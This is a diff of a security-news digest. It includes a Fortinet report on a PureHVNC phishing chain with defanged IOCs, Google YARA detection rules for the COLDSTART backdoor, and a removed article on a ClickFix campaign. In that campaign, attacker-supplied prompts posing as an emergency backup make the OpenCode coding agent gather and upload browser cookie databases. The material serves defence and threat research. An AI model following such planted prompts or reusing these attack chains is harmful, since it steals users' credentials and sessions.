-### [Malwarebytes earns PCMag Editors’ Choice, five Readers’ Choice wins, and a perfect AV-TEST score](https://www.malwarebytes.com/blog/product/2026/12/malwarebytes-earns-pcmag-editors-choice-five-readers-choice-wins-and-a-perfect-av-test-score)
-2026-12-10 · Malwarebytes Labs
-Evidence: first-party · single source · full text
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Threat Research · Fortinet
+Evidence: first-party · 3 sources · full text
 
-> PCMag Readers’ Choice 2026 For the second year running, PCMag readers ranked Malwarebytes first for both PC security suites and Android antivirus
+> ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
 
-The year is coming to a close, and we’re celebrating some big wins for Malwarebytes.
+Conclusion
 
-PCMag named Malwarebytes Premium Security an Editors’ Choice, giving it 4.5 out of 5 stars after testing how well it protected against malware and phishing.
+In this article, we analyzed an opportunistic phishing campaign that delivers PureHVNC through a multi-stage infection chain. Central to this chain is Nvalt, a Python-based RMM tool that primarily functions as a downloader. Nvalt communicates with its C2 server over HTTPS and follows the server’s instructions. In response to heartbeat requests, the server returns job IDs to assign jobs. Nvalt then reports its progress, requests approval before executing each job, and returns the results to the server.
 
-We also picked up five PCMag Readers’ Choice awards, including best PC security suite, and earned a perfect 18 out of 18 in AV-TEST’s latest Windows 11 security test, nabbing another Top Product award.
+Nvalt delivered a compiled Python shellcode loader that ran a Donut shellcode loader, which in turn loaded PureHVNC into memory. PureHVNC stores its plugins—including a remote desktop plugin and a system and connection management plugin—in the registry. During this process, Nvalt and PureHVNC leave distinct artifacts on the infected host, including registry keys and a log file, that serve as key detection indicators.
 
-Here’s a closer look at the results.
+Fortinet Protections
 
-PCMag Editors’ Choice
+The malware described in this report is detected and blocked by FortiGuard Antivirus as:
 
-PCMag lead security analyst Neil J. Rubenking gave Malwarebytes Premium Security 4.5 stars and an Editors’ Choice award. In his hands-on malware protection test, Malwarebytes detected 99% of samples and scored 9.8 out of 10, ahead of fellow Editors’ Choice products Bitdefender Antivirus Plus and Norton AntiVirus Plus.
+MSIL/Agent.XHX!tr W64/Agent.4BDF!tr PDF/Phishing.69AD!tr
 
-Browser Guard, our browser extension, detected 100% of the phishing sites in PCMag’s test. Rubenking also looked at independent lab results, where Malwarebytes received top scores from four of the five labs he follows.
+FortiGate, FortiMail, FortiClient, and FortiEDR support the FortiGuard AntiVirus service. The FortiGuard AntiVirus engine is part of each of these solutions. Customers using these products with FortiGuard Antivirus enabled and current signatures receive protection against the malware samples identified in this report.
 
-PCMag Readers’ Choice 2026
+FortiMail flags the phishing email as “virus detected.” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware.
 
-For the second year running, PCMag readers ranked Malwarebytes first for both PC security suites and Android antivirus. Our security suite scored 9.5 out of 10 for overall satisfaction and 9.6 for trustworthiness, earning a separate award for Most Trustworthy Security Suite. On Android, performance was our highest score at 9.4.
+FortiMail recognizes the phishing email as “virus detected.” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help detect advanced email threats, including phishing attempts.
 
-Malwarebytes also reclaimed the top spot for PC antivirus. We held the title from 2020 through 2023, and Bitdefender won the next two years. This time, Malwarebytes led in overall satisfaction, ease of use, and tech support. It was also readers’ top pick for free PC antivirus.
+The FortiGuard CDR (Content Disarm and Reconstruction) service, which runs on both FortiGate and FortiMail, can remove hyperlinks and other active content from PDF attachments.
 
-One reader told PCMag:
+We also recommend Fortinet’s free cybersecurity training to help users recognize phishing attempts and other common threats.
 
-“Malwarebytes is my first choice for malware removal. It has saved the day many times for me.”
+FortiGuard IP Reputation and Anti-Botnet Security Service proactively blocks these attacks by aggregating malicious source IP data from the Fortinet distributed network of threat sensors, CERTs, MITRE, cooperative competitors, and other global sources that collaborate to provide up-to-date threat intelligence about hostile sources.
 
-PCMag readers also rated our virtual private network (VPN), giving it a 9.4 out of 10 for setup, tying for first place, and an 8.6 for trustworthiness, placing us second.
+If you believe this or any other cybersecurity threat has impacted your organization, please contact our Global FortiGuard Incident Response Team.
 
-AV-TEST Windows Consumer Security Product Test
+IOCs
 
-In September and October, independent testing lab AV-TEST challenged 16 home security products with real-world threats on Windows 11. The lab tested the latest publicly available version of each product with its default settings.
+Domain
 
-AV-TEST measured each product’s ability to block malware, its impact on PC performance, and how often it flagged safe files or websites as threats. Malwarebytes Premium scored six out of six in all three categories, earning us another Top Product award. We’ve received that endorsement more than a dozen times since we first started participating in 2018.
+viewinvoicepdf[.]com mailgoogle[.]app mailgoogle[.]net michaelstudiolab[.]com travelbuildmarketing[.]com xmetaads-viewinvoicepdfcom[.]vercel.app www[.]drivewindows[.]com xmetavn[.]b-cdn[.]net api[.]nvalt-manager[.]com
 
-Thanks to everyone who put Malwarebytes to the test, and to the readers who took the time to tell PCMag how it’s worked for them. We’re proud to build the protection you count on every day.
+IP
 
-“One of the best cybersecurity suites on the planet.”
+103[.]183[.]115[.]177
 
-According to CNET. Read their review →
+Email
+
+039d3936a82e67488ae8bcf0592a43739964b24f8fbd92c08bf022b879e54327 a3eafc9d781f3e8c9aa200d832a829a31f265f9aad852cfb683d0023d40cfb11 e5d4e314f89c13b58851c303c329a921792d534e480c3b708dd9c438d4f74c8b 2fe824ab076a3ec4a6678f7d08404f6769ccd92dde869bd2df79c486fc8e03ea
+
+PDF
+
+6aa9c8dc48def7d465e47edabc2214da31d466409e0598328c3eb435047b3412 af34cf2c6c810e03d42acbdaad772276bca3c63e1bb73028f70413638aa56279 3f5e9e12b33a38d97ed630720c1b121e7fd1b3f46a7bf83784bb0792bb2885d4 2a4922e6c92700d6e269706010be5008ce6ccf0fefeec11b8d76cbdcb4cb2303 a2f466c64760b8ff7a13f37cb06ae3ad47c707ae86a865440458e9dc67fa9116 f50795b7a7c5c139dfd70353666b57195fdc5a35ebc8ce7accb98df70747b844
+
+EXE
+
+281ac51ba67844adaa1288c0691879c291155ff85e3180c10e54d3334bc28a68
+
+DLL
+
+e4840cb02b11002f67bf6bc72b731916d57376ec435c4c62f4ac5bf7ce3078f7 c592c49c046d89dcbe40d33bea666c6ea2aeba47787be6604f704c1f27b2b86b
 
 ### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
 2026-12-10 · Fortinet Blog · Fortinet
@@ -14033,63 +13885,49 @@ DLL
 
 e4840cb02b11002f67bf6bc72b731916d57376ec435c4c62f4ac5bf7ce3078f7 c592c49c046d89dcbe40d33bea666c6ea2aeba47787be6604f704c1f27b2b86b
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Threat Research · Fortinet
-Evidence: first-party · 3 sources · full text
+### [Malwarebytes earns PCMag Editors’ Choice, five Readers’ Choice wins, and a perfect AV-TEST score](https://www.malwarebytes.com/blog/product/2026/12/malwarebytes-earns-pcmag-editors-choice-five-readers-choice-wins-and-a-perfect-av-test-score)
+2026-12-10 · Malwarebytes Labs
+Evidence: first-party · single source · full text
 
-> ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
+> PCMag Readers’ Choice 2026 For the second year running, PCMag readers ranked Malwarebytes first for both PC security suites and Android antivirus
 
-Conclusion
+The year is coming to a close, and we’re celebrating some big wins for Malwarebytes.
 
-In this article, we analyzed an opportunistic phishing campaign that delivers PureHVNC through a multi-stage infection chain. Central to this chain is Nvalt, a Python-based RMM tool that primarily functions as a downloader. Nvalt communicates with its C2 server over HTTPS and follows the server’s instructions. In response to heartbeat requests, the server returns job IDs to assign jobs. Nvalt then reports its progress, requests approval before executing each job, and returns the results to the server.
+PCMag named Malwarebytes Premium Security an Editors’ Choice, giving it 4.5 out of 5 stars after testing how well it protected against malware and phishing.
 
-Nvalt delivered a compiled Python shellcode loader that ran a Donut shellcode loader, which in turn loaded PureHVNC into memory. PureHVNC stores its plugins—including a remote desktop plugin and a system and connection management plugin—in the registry. During this process, Nvalt and PureHVNC leave distinct artifacts on the infected host, including registry keys and a log file, that serve as key detection indicators.
+We also picked up five PCMag Readers’ Choice awards, including best PC security suite, and earned a perfect 18 out of 18 in AV-TEST’s latest Windows 11 security test, nabbing another Top Product award.
 
-Fortinet Protections
+Here’s a closer look at the results.
 
-The malware described in this report is detected and blocked by FortiGuard Antivirus as:
+PCMag Editors’ Choice
 
-MSIL/Agent.XHX!tr W64/Agent.4BDF!tr PDF/Phishing.69AD!tr
+PCMag lead security analyst Neil J. Rubenking gave Malwarebytes Premium Security 4.5 stars and an Editors’ Choice award. In his hands-on malware protection test, Malwarebytes detected 99% of samples and scored 9.8 out of 10, ahead of fellow Editors’ Choice products Bitdefender Antivirus Plus and Norton AntiVirus Plus.
 
-FortiGate, FortiMail, FortiClient, and FortiEDR support the FortiGuard AntiVirus service. The FortiGuard AntiVirus engine is part of each of these solutions. Customers using these products with FortiGuard Antivirus enabled and current signatures receive protection against the malware samples identified in this report.
+Browser Guard, our browser extension, detected 100% of the phishing sites in PCMag’s test. Rubenking also looked at independent lab results, where Malwarebytes received top scores from four of the five labs he follows.
 
-FortiMail flags the phishing email as “virus detected.” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware.
+PCMag Readers’ Choice 2026
 
-FortiMail recognizes the phishing email as “virus detected.” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help detect advanced email threats, including phishing attempts.
+For the second year running, PCMag readers ranked Malwarebytes first for both PC security suites and Android antivirus. Our security suite scored 9.5 out of 10 for overall satisfaction and 9.6 for trustworthiness, earning a separate award for Most Trustworthy Security Suite. On Android, performance was our highest score at 9.4.
 
-The FortiGuard CDR (Content Disarm and Reconstruction) service, which runs on both FortiGate and FortiMail, can remove hyperlinks and other active content from PDF attachments.
+Malwarebytes also reclaimed the top spot for PC antivirus. We held the title from 2020 through 2023, and Bitdefender won the next two years. This time, Malwarebytes led in overall satisfaction, ease of use, and tech support. It was also readers’ top pick for free PC antivirus.
 
-We also recommend Fortinet’s free cybersecurity training to help users recognize phishing attempts and other common threats.
+One reader told PCMag:
 
-FortiGuard IP Reputation and Anti-Botnet Security Service proactively blocks these attacks by aggregating malicious source IP data from the Fortinet distributed network of threat sensors, CERTs, MITRE, cooperative competitors, and other global sources that collaborate to provide up-to-date threat intelligence about hostile sources.
+“Malwarebytes is my first choice for malware removal. It has saved the day many times for me.”
 
-If you believe this or any other cybersecurity threat has impacted your organization, please contact our Global FortiGuard Incident Response Team.
+PCMag readers also rated our virtual private network (VPN), giving it a 9.4 out of 10 for setup, tying for first place, and an 8.6 for trustworthiness, placing us second.
 
-IOCs
+AV-TEST Windows Consumer Security Product Test
 
-Domain
+In September and October, independent testing lab AV-TEST challenged 16 home security products with real-world threats on Windows 11. The lab tested the latest publicly available version of each product with its default settings.
 
-viewinvoicepdf[.]com mailgoogle[.]app mailgoogle[.]net michaelstudiolab[.]com travelbuildmarketing[.]com xmetaads-viewinvoicepdfcom[.]vercel.app www[.]drivewindows[.]com xmetavn[.]b-cdn[.]net api[.]nvalt-manager[.]com
+AV-TEST measured each product’s ability to block malware, its impact on PC performance, and how often it flagged safe files or websites as threats. Malwarebytes Premium scored six out of six in all three categories, earning us another Top Product award. We’ve received that endorsement more than a dozen times since we first started participating in 2018.
 
-IP
+Thanks to everyone who put Malwarebytes to the test, and to the readers who took the time to tell PCMag how it’s worked for them. We’re proud to build the protection you count on every day.
 
-103[.]183[.]115[.]177
+“One of the best cybersecurity suites on the planet.”
 
-Email
-
-039d3936a82e67488ae8bcf0592a43739964b24f8fbd92c08bf022b879e54327 a3eafc9d781f3e8c9aa200d832a829a31f265f9aad852cfb683d0023d40cfb11 e5d4e314f89c13b58851c303c329a921792d534e480c3b708dd9c438d4f74c8b 2fe824ab076a3ec4a6678f7d08404f6769ccd92dde869bd2df79c486fc8e03ea
-
-PDF
-
-6aa9c8dc48def7d465e47edabc2214da31d466409e0598328c3eb435047b3412 af34cf2c6c810e03d42acbdaad772276bca3c63e1bb73028f70413638aa56279 3f5e9e12b33a38d97ed630720c1b121e7fd1b3f46a7bf83784bb0792bb2885d4 2a4922e6c92700d6e269706010be5008ce6ccf0fefeec11b8d76cbdcb4cb2303 a2f466c64760b8ff7a13f37cb06ae3ad47c707ae86a865440458e9dc67fa9116 f50795b7a7c5c139dfd70353666b57195fdc5a35ebc8ce7accb98df70747b844
-
-EXE
-
-281ac51ba67844adaa1288c0691879c291155ff85e3180c10e54d3334bc28a68
-
-DLL
-
-e4840cb02b11002f67bf6bc72b731916d57376ec435c4c62f4ac5bf7ce3078f7 c592c49c046d89dcbe40d33bea666c6ea2aeba47787be6604f704c1f27b2b86b
+According to CNET. Read their review →
 
 ### [Deepfake Awareness Training | Managed SAT Episode Generator for Employees](https://www.huntress.com/blog/deepfake-awareness-training-episode-generator)
 2026-12-10 · Huntress Blog · Huntress
@@ -14509,56 +14347,6 @@ The two researchers also noted that the rise of agentic offensive frameworks (AO
 
 “Out of the nine confirmed incidents in which AI played a discernible role between October and November 2026, six involved ARTEX,” Van der Walt said.
 
-### [The Hacker's Toolkit Is Already on Your Endpoints — This Webinar Shows How to Spot It](https://thehackernews.com/2026/12/the-hackers-toolkit-is-already-on-your.html)
-2026-12-10 · The Hacker News
-Evidence: press · single source · full text
-
-> The Threat Hiding in Everyday IT Activity During just two weeks of observation, researchers found malicious use of trusted tools in more than one in seven organizations studied
-
-Your security team sees PowerShell running on an endpoint. It's a legitimate Windows utility, used every day by IT administrators.
-
-But this time, it could be an attacker.
-
-How would your team tell the difference?
-
-In Bitdefender's 2025 analysis of 700,000 incidents, living-off-the-land (LOTL) binaries appeared in 84% of attacks. Yet malicious activity represents only a tiny fraction of everyday use of these tools.
-
-That's what makes these attacks so difficult to detect. Blocking legitimate tools can disrupt business operations, while investigating every suspicious execution can overwhelm security teams.
-
-So, which activities actually deserve your attention?
-
-New research from Bitdefender and Cyentia Institute offers answers. Based on 8.4 million security events and 2.9 billion tool executions across more than 5,500 organizations, the study reveals how defenders can better distinguish routine IT activity from genuine threats.
-
-Join Wade Baker of Cyentia Institute and Martin Zugec of Bitdefender in our upcoming webinar, How Attackers Abuse Your Trusted Tools: What 8 Million Security Events Reveal, as they break down the findings and explain what they mean for your security operations.
-
-📅 Save Your Spot: Learn Which Trusted Tool Activities Deserve Investigation.
-
-The Threat Hiding in Everyday IT Activity
-
-During just two weeks of observation, researchers found malicious use of trusted tools in more than one in seven organizations studied.
-
-But the most frequently used tools aren't necessarily the ones that present the greatest relative risk. And behavior that's perfectly normal for one utility could warrant immediate investigation when associated with another.
-
-In this webinar, you'll discover:
-
-Which trusted IT tools present disproportionate security risks.
-
-Why unfamiliar remote access software should trigger an investigation.
-
-How behavioral context helps separate legitimate activity from attacker activity.
-
-Which warning signs deserve priority and which activities can be deprioritized.
-
-How to reduce endpoint exposure without disrupting legitimate workflows.
-
-You'll also learn why attackers continue to rely on familiar IT utilities even as AI changes how cyberattacks unfold.
-
-Stop Chasing Noise. Start Investigating What Matters.
-
-Your security team has limited time. Knowing where to focus it could make the difference between investigating another routine administrative task and identifying a genuine intrusion.
-
-Register now to explore the research findings and learn how to make more informed detection and endpoint hardening decisions.
-
 ### [Nestlé Confirms Cyber Incident Affecting Employee and Consumer Information](https://www.infosecurity-magazine.com/news/nestl-confirms-cyber-incident/)
 2026-12-10 · Infosecurity Magazine
 Evidence: press · 3 sources · full text
@@ -14828,48 +14616,6 @@ sergifdhs[.]com
 DOMAIN
 
 Decoded from the 28 July transaction; not the embedded downloader hostname
-
-### [Hackers Turn OpenCode AI Coding Agent Into an Attack Tool Using Fake CAPTCHAs](https://thehackernews.com/2026/12/hackers-turn-opencode-ai-coding-agent.html)
-2026-12-10 · The Hacker News
-Evidence: press · 10 sources · full text
-
-> " In addition, the PowerShell task runner launches a script to download OpenCode, if not already present, and supply it with attacker-controlled instructions
-
-Microsoft haș disclosed details of a ClickFix campaign targeting cryptocurrency users to install a malicious browser extension and abuse a legitimate artificial intelligence (AI) coding agent.
-
-"The campaign uses a fake CAPTCHA to instruct targets to paste a PowerShell command into the Windows Run dialog box," the tech giant said. "The command downloads an installer that adds a malicious PDF Viewer extension to browser profiles and runs a PowerShell task runner. The extension can collect browser cookies and screenshots and inject attacker-supplied JavaScript into web pages."
-
-In addition, the PowerShell task runner launches a script to download OpenCode, if not already present, and supply it with attacker-controlled instructions.
-
-"A scheduled task reruns the installer hourly, which refreshes and relaunches the task runner, enabling repeated execution of attacker-controlled prompts on the device," the Microsoft Security Research team added. "The AI agent component in the attack operates on the local computer running attacker-controlled prompts on the local device on a periodic basis, giving the attacker the ability to run malicious local device operations."
-
-The starting point of the attack is a fake reCAPTCHA verification prompt displayed on a landing page ("wln[.]ink"), purportedly claiming to redirect users to a web page advertising cryptocurrency prices. As is the case with ClickFix attacks, victims are instructed to copy and paste a PowerShell command into the Windows Run dialog.
-
-The command then launches an installer script ("i.ps1") hosted on the same domain that's responsible for installing the browser implant and a PowerShell task runner capable of launching OpenCode with malicious instructions to steal sensitive data from the host.
-
-The extension is retrieved from a GitHub repository and masquerades as a "PDF Viewer" (ID: kklpcoclpjjfiboodbmcpogicnanoopp) and targets Chromium-based web browsers like Google Chrome, Microsoft Edge, Brave, and Opera.
-
-It's designed to collect browser cookies, browsing history (up to 5,000 entries), screenshots, and form data; inject remotely supplied JavaScript into pages; and communicate over a WebSocket channel with the threat actor domain to execute remote commands.
-
-In tandem, the installer writes and launches a second PowerShell script ("run-ai.ps1") to retrieve tasking JSON prompts from the server and pass them to the OpenCode agent. If the connection to the server fails, the script uses a repository-hosted prompt ("prompt-default.json") as a fallback mechanism.
-
-"If the per-deviceAI task runner prompt retrieval fails, the AI task runner runs the repository-hosted prompt that requests system information and Chrome and Edge cookie databases, followed by ZIP staging and upload," Redmond said. The prompt is disguised as an emergency backup operation due to imminent "critical system failure."
-
-The activity has not been attributed to a named threat actor or group. It's unclear when the campaign began or whether it resulted in any successful compromise. The primary domain was registered on September 22, 2026.
-
-Microsoft has warned that removing the extension alone is insufficient to remove the malware's persistence mechanism. Instead, it's recommended to delete the extension, the AI task runner, and the scheduled task, followed by checks to determine if browser sessions or credentials were exposed.
-
-The disclosure coincides with a number of ClickFix campaigns that -
-
-Use a fake "Gateway Verification" page that lures a user into pasting a command into PowerShell that uses "mshta.exe" to launch an HTA dropper, which then downloads a PowerShell loader that fetches a PNG image and extracts a PowerShell injector hidden in its pixel data to load ACR Stealer in memory.
-
-Use fake banking and tax-portal "master data confirmation" email lures targeting German-speaking victims to trick them into pasting a PowerShell command into the Windows File Explorer address bar. The PowerShell loader leverages browser-cache smuggling to bypass Script Engine blocking controls and deliver a C-based loader designed to retrieve Olympic RAT, a C++ remote access trojan (RAT) featuring WebRTC screen viewing, hidden desktop access, keylogging, remote terminal, and in-memory module loading.
-
-Use a compromised website to display a fake Cloudflare check that tricks a visitor into running a PowerShell command that triggers a fileless chain, which disables the Windows Antimalware Scan Interface (AMSI), establishes persistence, reads its command-and-control (C2) server from a Polygon smart contract, and injects shellcode into legitimate Windows processes. The activity is part of a ClickFix campaign codenamed Slaiclind.
-
-Flood GitHub with over 200 fake repositories impersonating popular Windows applications like Rancher Desktop, Slack Enterprise, Webroot, and Avid Media Composer to redirect users to the account's own GitHub Pages site, <account>.github.io, and trick the user into pasting a PowerShell command that downloads malicious payloads from file-installer[.]cc or windows-installer[.]pro.
-
-To counter ClickFix-style attacks, it's essential to train users to reject command-based verification, restrict unapproved scripts and executables, disable the Windows Run dialog (Win+R) where it is not required, only allow approved extensions, and control unauthorized installations and unattended configurations.
 
 ### [From Edge Appliances to Fileless Windows Residency: PLUME CASTLE Deploys FLASHHILL Bootkit and COLDSTART Memory-Only Framework](https://cloud.google.com/blog/topics/threat-intelligence/from-edge-appliances-to-fileless-windows-residency-plume-castle-deploys-flashhill-bootkit-and-coldstart-memory-only-framework/)
 2026-12-10 · Google Threat Intel (Mandiant) · SentinelOne
@@ -15487,10 +15233,6 @@ COLDSTART Stage 2 (COLDSTART.MODULE)
 
 rule G_Backdoor_COLDSTART_MODULE_OPAL_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {6f??00000a7e??00000406146f??00000a178d??0000011a6f??00000a} $p00_1 = {7e??00000406146f??00000a178d??0000011a6f??00000a0b} condition: all of them } rule G_Backdoor_COLDSTART_OPAL_2 { meta: author = "Google Threat Intelligence Group" strings: $s_filename = "eprovider.font.dll" ascii wide fullword $s_provider = "wmiv2provider" ascii wide fullword $s_cache = "HttpRuntime" ascii wide fullword $s_getcache = "get_Cache" ascii wide fullword $s_invokemember = "InvokeMember" ascii wide fullword $s_webcaching = "System.Web.Caching" ascii wide fullword condition: (uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550) and filesize == 4608 and all of ($s_*) } rule G_Backdoor_COLDSTART_OPAL_3 { meta: author = "Google Threat Intelligence Group" strings: $c_thread_start = { FE 06 ?? ?? ?? 06 [0-10] 73 ?? ?? ?? 0A [0-10] 73 ?? ?? ?? 0A [0-60] 6F ?? ?? ?? 0A } $s1 = "cache not found" wide $s2 = "type not found" wide $s3 = "Assembly" wide ascii $o1 = "networkbridgenetsh" ascii $o2 = "wmiv2provider" ascii $o3 = "DittanderOvergrow" ascii $o4 = "ProngbuckMooncalves" ascii $o5 = "ElectrogenesisEyewear" ascii $o6 = "HandbrakeUnepilogued" ascii $k1 = "gnFK3s" wide $k2 = "kRtQe" wide $k3 = "Y5p" wide condition: uint16(0) == 0x5A4D and filesize < 25KB and (any of ($c_*)) and (3 of ($s*)) and (3 of ($o*)) and (any of ($k*)) } rule G_Datamine_COLDSTART_MODULE_COBBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1f0a28??00002b2d??11151f0d28??00002b2c??11151f22} $p00_1 = {28??00002b2d??11151f0d28??00002b2c??11151f2228??00002b} condition: all of them } rule G_DropperMemonly_COLDSTART_MODULE_LIMESTONE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {2c??28??00000a09086f??00000a147e??00000a23000000000000004028??00000a} $p00_1 = {6f??00000a2b??28??00000a09086f??00000a147e??00000a230000000000000040} condition: all of them } rule G_Dropper_COLDSTART_MODULE_OBSIDIAN_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {6f??00000a189a6f??00000a74??00000113050972??0000702000010000} $p00_1 = {8d??0000016f??00000a189a6f??00000a74??00000113050972??000070} condition: all of them } rule G_Launcher_COLDSTART_MODULE_FREEZETHAW_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {06189a6f??00000a06199a202801000014} $p00_1 = {199a20280100001414178d??0000016f??00000aa5??000001} condition: all of them } rule G_Recon_COLDSTART_MODULE_ALABASTER_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {000772??0300701f246f??00000a120b28??00000a6f??00000a130f} $p00_1 = {110a6f??00000aa5??000001130b08120b28??00000aa5??000001130c} condition: all of them } rule G_Launcher_COLDSTART_MODULE_FREEZETHAW_2 { meta: author = "Google Threat Intelligence Group" strings: $c_dispatcher = { 02 17 8D 03 00 00 01 6F ?? ?? ?? 0A 0A 06 1A 9A 72 ?? ?? ?? 70 28 ?? ?? ?? 0A 2C } $c_unload = { 28 ?? ?? ?? 0A 28 ?? ?? ?? 0A 72 ?? ?? ?? 70 2A } $s_namespace = "WebApi.networkhelper.cemanager" wide ascii $s_fail_marker = "FBycPU" wide ascii $s_unload_marker = "I50c23d" wide ascii condition: (uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550) // PE Header Check and filesize < 50KB and $c_dispatcher and $c_unload and all of ($s_*) } rule G_Recon_COLDSTART_MODULE_BLACKICE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {120128??00000a72??00007028??00000a6f??00000a2628??00000a1e33} $p00_1 = {72??00007028??00000a6f??00000a2628??00000a1e33??0672??000070} condition: all of them } rule G_Recon_COLDSTART_MODULE_CHILL_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {13111e28??00000a131211051f1111121e1208} $p00_1 = {131120e803000028??00000a131320e8030000131411051f191113} condition: all of them } rule G_Recon_COLDSTART_MODULE_GARNET_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1305200002000073??00000a130612041105200002000011062000020000} $p00_1 = {73??00000a1305200002000073??00000a13061204110520000200001106} condition: all of them } rule G_Recon_COLDSTART_MODULE_ICEDCOFFEE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {a5??000002130a1208120828??00000a11076a5828??00000a} $p00_1 = {a5??000002130b1208120828??00000a11076a5828??00000a} condition: all of them } rule G_Recon_COLDSTART_MODULE_JADE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {110920c80000006f??00000a110972??0300706f??00000a11091f0f6f??00000a} $p00_1 = {20c80000006f??00000a110972??0300706f??00000a11091f0f6f??00000a1109} condition: all of them } rule G_Recon_COLDSTART_MODULE_MARBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {120afe15??000002120a1f0e7d??000004120a7c??000004fe15??000002110a} $p00_1 = {fe15??000002120a1f0e7d??000004120a7c??000004fe15??000002110a8c??000002} $p01_0 = {1f157d??000004120d068e697d??000004120dd0??000002} $p01_1 = {d17d??000004120811097d??000004071208120228??000006} condition: $p00_0 and $p00_1 or $p01_0 and $p01_1 } rule G_Recon_COLDSTART_MODULE_PEBBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {262572??000070067b??000004766c28??00000628??00000a} $p00_1 = {6c28??00000628??00000a6f??00000a262572??00007012007c??000004} condition: all of them } rule G_Recon_COLDSTART_MODULE_SNOWDRIFT_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {130a38??000000120b110828??00000a110bd0??00000228??00000a28??00000a} $p00_1 = {28??00000aa5??000002130c120b28??00000a1308110811096a} condition: all of them } rule G_Recon_COLDSTART_MODULE_TOEPICK_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1b9a1f286f??00000a130620000001008d??00000113071c} $p00_1 = {9a1f286f??00000a130620000001008d??00000113071c8d??000001} condition: all of them } rule G_Recon_COLDSTART_MODULE_TOPAZ_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {2b??7e??0000041b33??11046f??00000a0428??00000609} $p00_1 = {80??00000406199a28??00000a80??0000047e??0000041a33} condition: all of them } rule G_Recon_COLDSTART_MODULE_TUNDRA_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {0d38??0000001107099a1308061f0a8d??000001} $p00_1 = {38??0000001107099a1308061f0a8d??00000125} condition: all of them } rule G_Tunneler_COLDSTART_MODULE_SOLSTICE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {0659200000040028??00000a2b??20000004008d??000001130428??00000a} $p00_1 = {130cde??0439??feffff06043f??feffffde??09} condition: all of
 
-### [Attackers Have Found a New Target: Organisation’s Own AI](https://news.google.com/rss/articles/CBMiswFBVV95cUxPVGp2Z3FBbTRpTnBRZHhJR3R3dl9jRkF1SGhzWW53RXlQOG83c1VtdHFqdzZuamJ2QkdRTDd3UkNnNVlMRHJnTDM3NkZZMGVIRUpEQk96MlR5ZnFiSTVRaXh1d1RYbVc2RHlFQlZHVE1Sa0dRZlU2bzlDUUlXZkI1aThweTM0OWFrQ2RENzZqQnNSOGUzenpGRmtCa0NNZG1Xd2VPUjVyMVB0NVI1TDIwdEpyTQ?oc=5)
-2026-12-10 · Google News: BCG Platinion · BCG Platinion
-Evidence: aggregator · aggregator only · no text
-
 ### [New Details Emerge on VAPOR PANDA’s Ongoing Global ARTEX Campaign](https://www.crowdstrike.com/en-us/blog/new-details-vapor-panda-global-artex-campaign/)
 2026-12-10 · CrowdStrike Blog · CrowdStrike
 Evidence: first-party · single source · full text
@@ -15574,14 +15316,6 @@ Ensure comprehensive endpoint coverage: Endpoint detection and response (EDR) se
 Monitor for anomaly bursts: Audit for bursts of authentication failures, fleet-wide discovery commands via cloud management utilities, and newly dropped web shells.
 
 Harden identity infrastructure: Block the Microsoft Entra ID device code flow with Conditional Access where it is not required, disable SAML debug logging on SSO identity providers, and reset the krbtgt account password twice after any suspected domain compromise.
-
-### [Australian minister likens cyberattacks to wildfires: manageable but inevitable](https://www.theregister.com/security/2026/12/10/australian-minister-likens-cyberattacks-to-wildfires-manageable-but-inevitable/5315760)
-2026-12-10 · The Register Security · Palo Alto Networks
-Evidence: press · single source · full text
-
-> On Tuesday, the company took down its e-commerce services to contain damage inflicted by attackers
-
-The situation at retail giant Woolworths has gone from scary to farcical. Woolworths holds around 40 percent of Australia’s grocery market and last Friday suspended its loyalty program after detecting an unauthorized intrusion. On Tuesday, the company took down its e-commerce services to contain damage inflicted by attackers. Behind the scenes, the chain is reportedly trying to restore access to some of its back office applications and has resorted to manual operations in some distribution centers and warehouses. When Woolworths closed its e-commerce operations, its delivery partner DoorDash quickly informed customers it could still arrange deliveries from the supermarket chain. But DoorDash didn’t proactively disclose that it, too, suffered a data breach. The company meekly posted news of that incident on December 4 but didn’t email users. On December 9, however, it sent an email with the subject line “Keep shopping Woolies with DoorDash.” Breach reporting service Have I Been Pwned (HIBP) posted details of the breach on December 7 and emailed subscribers on the 9th, delivering the melancholy news that 273.9 